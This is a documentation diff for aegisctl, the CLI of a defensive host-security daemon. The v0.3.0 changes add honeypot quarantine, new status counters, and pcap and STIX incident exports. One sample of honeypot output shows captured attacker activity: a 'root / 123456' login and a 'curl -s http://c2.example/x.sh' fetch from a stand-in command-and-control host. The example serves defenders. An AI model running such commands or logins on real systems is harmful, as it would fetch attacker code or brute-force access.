@@ -36,17 +36,22 @@ aegisctl status
 Shows the daemon's version, mode and health counters, then its probes.
 
 ```text
-version                                0.2.3
-mode                                   audit
+version                                0.3.0
+mode                                   enforce
 uptime                                 2h 14m
 events                                 1843920
 dropped events                         0
+quarantine network                     honeypot
 open incidents                         1
+observing incidents                    1
+honeypot down fallbacks                0
+hold device list errors                0
 incident write errors                  0
 incidents dropped                      0
 verifications skipped                  0
 defer queue overflows                  0
 incident repeats not recorded          0
+enforce jobs dropped                   0
 telemetry dropped: journald            0
 telemetry dropped: otlp queue full     0
 telemetry dropped: otlp export failed  0
@@ -66,8 +71,21 @@ What each row means, with its key in `--json` output:
 - **events** (`events_total`): probe events processed.
 - **dropped events** (`dropped_events`): events the kernel ring buffer
   had no room for.
+- **quarantine network** (`network`, from v0.3.0): `drop` or
+  `honeypot`, from [`[quarantine] network`](configuration.md#quarantine).
 - **open incidents** (`incidents_open`): incidents loaded. Incidents
   don't close yet, so that's all of them.
+- **observing incidents** (`incidents_observing`, from v0.3.0): trees
+  running in [honeypot mode](Honeypot-mode) right now.
+- **honeypot down fallbacks** (`honeypot_down`, from v0.3.0):
+  observations ended, or never opened, because the honeypot wasn't
+  listening or wasn't accepting. Each of those trees got drop
+  quarantine instead.
+- **hold device list errors** (`hold_device_errors`, from v0.3.0):
+  times aegisd couldn't read the numbers of the devices a held tree
+  may not open (macvtap, ipvtap, vhost-vdpa, vhost-scsi) from `/proc`,
+  had more than 16, or couldn't hand them to the kernel. tun, kvm,
+  vhost-net and vhost-vsock stay refused regardless.
 - **incident write errors** (`incident_errors`): incident writes that
   failed.
 - **incidents dropped** (`incident_dropped`): decisions lost to a full
@@ -92,9 +110,9 @@ What each row means, with its key in `--json` output:
   lost.
 - **probes** (`probes`): each probe's name and hook.
 
-Every counter counts from when aegisd started. Apart from `events` and
-`incident repeats not recorded`, anything other than 0 means some events
-or records were lost; see
+Every counter counts from when aegisd started. Apart from `events`,
+the two incident counts and `incident repeats not recorded`, anything
+other than 0 means something was lost or fell back; see
 [troubleshooting](Troubleshooting#counters-in-aegisctl-status).
 
 ## `preflight`
@@ -128,6 +146,7 @@ AEG-20261020-141500-fedcba9876543210  quarantined       released  92.5   5150   
 | ------------- | ---------------------------------------------------------- |
 | `throttled`   | the tree runs in its CPU- and memory-limited scope         |
 | `quarantined` | the tree is in its quarantine scope, frozen                |
+| `observing`   | quarantined and running in [honeypot mode](Honeypot-mode)    |
 | `held`        | kernel holds only: the move or the freeze failed           |
 | `released`    | you ended it with `incidents release`                      |
 | `killed`      | you ended it with `incidents kill`                         |
@@ -146,7 +165,7 @@ With nothing to show it prints `No incidents.`
 
 ## Incident ids
 
-`show` and `timeline` take an id in the exact form
+Every `incidents` command but `list` takes an id in the exact form
 `AEG-YYYYMMDD-HHMMSS-` plus 16 lowercase hex digits. Anything else is
 refused before the daemon is asked:
 
@@ -186,9 +205,44 @@ Evidence times are converted from boot-relative timestamps. For an
 incident from an earlier boot they print as `boot+<seconds>s (previous
 boot)`.
 
-With `--json`, you get `incident.json` exactly; see
-[incidents](Incidents#incidentjson). `show` finds an incident by id
-even when it's too old for `list`.
+From v0.3.0, an incident the honeypot observed ends with what its
+sessions saw, grouped by protocol: where the tree connected, the names
+it looked up, the logins it tried, the commands it ran, its HTTP
+requests and headers, and the SHA-256 of every payload it sent. Each
+line shows once, however many sessions repeat it, and a protocol lists
+at most 20 before it counts the rest. Past 20, each kind takes a turn,
+logins and payloads first, so a flood of headers can't push the
+password out of sight:
+
+```text
+honeypot (3 sessions)
+  dns (1 session)
+    query  A c2.example -> 198.18.0.1
+    dst    198.18.0.53:53
+  ssh (2 sessions)
+    login    root / 123456
+    payload  9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
+    command  uname -a
+    command  curl -s http://c2.example/x.sh
+    dst      198.18.0.1:22
+    and 4 more
+```
+
+aegisd files at most 4,096 sessions into one incident. Past that it
+deletes them, records `honeypot_cap_reached` on the timeline once, and
+`show` ends with `filing stopped at its cap; later sessions were not
+kept`. Sessions it couldn't read back are counted on a line of their
+own: `and 12 more sessions not read`.
+
+An incident with no sessions, such as any drop-mode quarantine, has no
+`honeypot` section at all.
+
+With `--json`, you get `incident.json`; see
+[incidents](Incidents#incidentjson). Sessions add one key to it, a
+`honeypot` array with one object per protocol: `protocol`, `sessions`,
+`lines` (each a `kind` and a `value`) and `more`, the lines left out;
+and `honeypot_unread`, the sessions not read, when there are any.
+`show` finds an incident by id even when it's too old for `list`.
 
 ## `incidents timeline <id>`
 
@@ -212,10 +266,86 @@ goes, and the verdict after them.
 ```
 
 A timeline that reached its 10,000-line cap ends with a row saying
-`timeline truncated at 10000 lines`.
+`timeline truncated at 10000 lines`. From v0.3.0, each filed honeypot
+session gets a row (`honeypot  http to 1.2.3.4:80 (c2.example)`), and
+so does the filing cap (`honeypot  filing stopped at 4096 sessions`).
 
 With `--json`, you get the lines of `timeline.jsonl` as a JSON array;
 see [incidents](Incidents#timelinejsonl).
+
+## `incidents pcap <id>`
+
+From v0.3.0.
+
+```sh
+aegisctl incidents pcap AEG-20261019-093000-0123456789abcdef > inc.pcap
+```
+
+Writes every honeypot session of the incident as one pcap, packets in
+time order, ready for Wireshark, tcpdump or Zeek. The packets are
+rebuilt from what each side sent, with the addresses the tree meant to
+reach. Raw IPv4, so there is no link layer.
+
+It won't write to a terminal: `stdout is a terminal; redirect it to a
+file (> incident.pcap)`. The pcap stops at 256 MiB, or a million
+packets. Sessions go in oldest first, and once one doesn't fit, it and
+every newer one are left out. A session whose pcap is damaged is left
+out too, by name. Each reason gets a line on stderr:
+
+<!-- markdownlint-disable MD013 -->
+```text
+aegisctl: left out of the pcap: 3 newer sessions past the 256 MiB or 1048576-record cap
+```
+<!-- markdownlint-enable MD013 -->
+
+An incident with nothing to send, because it has no sessions or none
+that fit, is an error, exit code 1, and nothing is written:
+
+<!-- markdownlint-disable MD013 -->
+```text
+aegisctl: aegisd: nothing to export: no honeypot sessions were filed into this incident
+```
+<!-- markdownlint-enable MD013 -->
+
+aegisd runs two exports at a time. A third gets
+`aegisd: busy: 2 pcap exports are running; try again`.
+
+## `incidents stix <id>`
+
+From v0.3.0.
+
+```sh
+aegisctl incidents stix AEG-20261019-093000-0123456789abcdef > inc.json
+```
+
+Prints a [STIX 2.1](https://docs.oasis-open.org/cti/stix/v2.1/) bundle
+for your threat intel platform. In it:
+
+- an `identity` for this host;
+- one `observed-data` that refers to everything below;
+- for each process in the tree, a `process` with its `file` and
+  `directory`;
+- for each session, a `network-traffic` to an `ipv4-addr`, with the
+  JA4 fingerprint as `x_aegis_ja4` when there was a TLS hello;
+- a `domain-name` for every name looked up or sent as SNI, and a
+  `file` with the SHA-256 of every payload;
+- an `indicator` for each of those domains and payload hashes.
+
+Export the same incident twice and you get the same bytes. The
+observables (domains, addresses, files, directories, traffic) carry
+the ids STIX 2.1 itself derives from their values, so the same domain
+has the same id in every incident's bundle, and in any other tool's.
+A `process` has nothing STIX derives an id from, so it, the
+`identity`, the `observed-data` and the indicators get a UUIDv5 of the
+incident id, the type and a value. Every `created` and `modified` is
+the incident's own `created`. `first_observed` and `last_observed`
+span the incident and all its sessions. A drop-mode incident still
+exports: the host, its processes and the observation.
+
+A bundle holds at most 20,000 objects and 12 MiB of them. Sessions past
+either, or that couldn't be read, are left out, and `observed-data`
+gets `"x_aegis_truncated": true`. When filing stopped at its cap,
+`observed-data` also says so in `x_aegis_note`.
 
 ## `incidents release <id>`
 
@@ -227,7 +357,10 @@ aegisctl incidents release AEG-20261019-093000-0123456789abcdef
 
 Undoes what enforce mode did to an incident. A quarantined tree loses
 its kernel holds while it's still frozen, then is thawed and gets its
-network back; a throttled one loses its CPU and memory limits. The tree
+network back; a throttled one loses its CPU and memory limits. An
+observed tree is frozen first, then released the same way, with every
+hold the kernel copied to its children and every honeypot rule
+removed. The tree
 stays in its scope, so a released quarantine's accounting remains under
 `aegis-quarantine.slice`.
 
@@ -259,7 +392,7 @@ aegisctl incidents kill AEG-20261019-093000-0123456789abcdef
 ```
 
 Sends SIGKILL to a quarantined tree, frozen or not, and removes its
-network rule. It prints `killed <id>`.
+network rules, the honeypot's included. It prints `killed <id>`.
 
 A throttled incident has nothing to kill: aegisctl says
 `<id> was only throttled; release it instead`. Kill also refuses an
@@ -275,7 +408,10 @@ Paths and process names come from whatever ran, and an attacker
 controls both. Before printing them, `aegisctl` turns control
 characters and bidirectional or zero-width marks into visible escapes
 such as `\x1b` or `\u{202e}`, so a crafted name can't rewrite your
-terminal. `--json` output is standard JSON escaping.
+terminal. The same goes for everything the honeypot recorded, which
+the observed tree controls. JSON output, `--json` and `incidents stix`,
+writes those characters as `\u` escapes, which parse back to the same
+string.
 
 ## Errors
 
@@ -293,6 +429,9 @@ Errors go to stderr, prefixed with `aegisctl:`, with exit code 1.
   runs when the enforcer gets to it, so don't send it again.
   (Before v0.2.1 this said `timed out waiting for the enforcer`.)
 
+- `aegisd is older than this aegisctl and can't answer that; it needs
+  v0.3.0 or later`: `pcap` and `stix` against an older daemon.
+
 Replies over 16 MiB are refused rather than read.
 
 ## The protocol
@@ -303,8 +442,12 @@ Requests are `"Status"`, `"IncidentsList"`,
 `{"IncidentShow":{"id":"<id>"}}` and
 `{"IncidentTimeline":{"id":"<id>"}}`, and from v0.2.0
 `{"IncidentRelease":{"id":"<id>"}}` and `{"IncidentKill":{"id":"<id>"}}`,
-which answer `{"Done":"<message>"}`. An error comes back as
-`{"error":"<message>"}`.
+which answer `{"Done":"<message>"}`. From v0.3.0,
+`{"IncidentStix":{"id":"<id>"}}` answers `{"Stix":<bundle>}`, and
+`{"IncidentPcap":{"id":"<id>"}}` answers
+`{"Pcap":{"bytes":<n>,"sessions":<n>,"left_out":<n>}}`, followed by
+exactly `bytes` bytes of pcap and then the next reply. An error comes
+back as `{"error":"<message>"}`.
 
 ```sh
 echo '"Status"' | socat - UNIX-CONNECT:/run/aegis-v2/aegisd.sock
@@ -315,4 +458,4 @@ stable interface.
 
 ---
 
-From [`docs/aegisctl.md`](https://github.com/jamesconwaydev/aegis-v2/blob/v0.2.3/docs/aegisctl.md) at v0.2.3.
+From [`docs/aegisctl.md`](https://github.com/jamesconwaydev/aegis-v2/blob/v0.3.0/docs/aegisctl.md) at v0.3.0.
